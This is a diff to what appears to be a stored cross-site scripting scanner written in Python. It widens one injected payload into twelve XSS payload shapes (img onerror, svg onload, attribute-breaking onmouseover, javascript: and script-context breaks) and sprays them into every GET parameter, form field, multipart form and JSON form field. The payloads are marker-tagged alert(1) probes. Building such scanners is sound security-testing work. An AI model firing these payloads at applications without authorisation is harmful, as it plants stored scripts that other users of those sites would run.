@@ -3,35 +3,76 @@ from __future__ import annotations
 from . import detect, params, payloads, waf
 
 
-def _store_payload(mk):
-    return '"><img src=x id=' + mk + ' onerror=alert(1)>'
+_STORE_SHAPES = (
+    '"><img src=x id={mk} onerror=alert(1)>',
+    "'><img src=x id={mk} onerror=alert(1)>",
+    '</textarea><svg id={mk} onload=alert(1)>',
+    '</title><svg id={mk} onload=alert(1)>',
+    '</script><svg id={mk} onload=alert(1)>',
+    '<svg id={mk} onload=alert(1)>',
+    '" onmouseover=alert(1) id={mk} x="',
+    "' onmouseover=alert(1) id={mk} x='",
+    'javascript:alert(1)//{mk}',
+    "';alert(1)//{mk}",
+    '`;alert(1)//{mk}',
+    '{mk}"><svg onload=alert(1)>',
+)
 
 
-def inject(client, get_targets, forms):
+def _store_payloads():
+    out = []
+    for shape in _STORE_SHAPES:
+        mk = payloads.marker()
+        out.append((mk, shape.format(mk=mk)))
+    return out
+
+
+def _field_value(name, values):
+    if values and values.get(name):
+        return values[name]
+    return "1"
+
+
+def inject(client, get_targets, forms, json_forms=None):
     sent = []
     for url in get_targets or []:
         for name in params.injectable(url):
-            mk = payloads.marker()
-            pay = _store_payload(mk)
-            try:
-                client.get(params.set_param(url, name, pay))
-            except Exception:
-                continue
-            sent.append({"marker": mk, "payload": pay, "source_url": url,
-                         "param": name, "source_method": "GET"})
+            for mk, pay in _store_payloads():
+                try:
+                    client.get(params.set_param(url, name, pay))
+                except Exception:
+                    continue
+                sent.append({"marker": mk, "payload": pay, "source_url": url,
+                             "param": name, "source_method": "GET"})
     for form in forms or []:
         action = form["action"]
         fields = form["fields"]
+        values = form.get("values")
+        multipart = bool(form.get("multipart"))
         for name in fields:
-            mk = payloads.marker()
-            pay = _store_payload(mk)
-            body = {f: (pay if f == name else "1") for f in fields}
-            try:
-                client.post(action, body)
-            except Exception:
-                continue
-            sent.append({"marker": mk, "payload": pay, "source_url": action,
-                         "param": name, "source_method": "POST"})
+            for mk, pay in _store_payloads():
+                body = {f: (pay if f == name else _field_value(f, values))
+                        for f in fields}
+                try:
+                    client.post(action, body, multipart=multipart)
+                except Exception:
+                    continue
+                sent.append({"marker": mk, "payload": pay, "source_url": action,
+                             "param": name, "source_method": "POST"})
+    for form in json_forms or []:
+        action = form["action"]
+        fields = form["fields"]
+        values = form.get("values")
+        for name in fields:
+            for mk, pay in _store_payloads():
+                body = {f: (pay if f == name else _field_value(f, values))
+                        for f in fields}
+                try:
+                    client.post_json(action, body)
+                except Exception:
+                    continue
+                sent.append({"marker": mk, "payload": pay, "source_url": action,
+                             "param": name, "source_method": "POST-JSON"})
     return sent
 
 
@@ -79,6 +120,6 @@ def harvest(client, pages, sent, max_pages=200):
     return findings
 
 
-def run(client, get_targets, forms, pages, max_pages=200):
-    sent = inject(client, get_targets, forms)
+def run(client, get_targets, forms, pages, max_pages=200, json_forms=None):
+    sent = inject(client, get_targets, forms, json_forms=json_forms)
     return harvest(client, pages, sent, max_pages=max_pages), sent
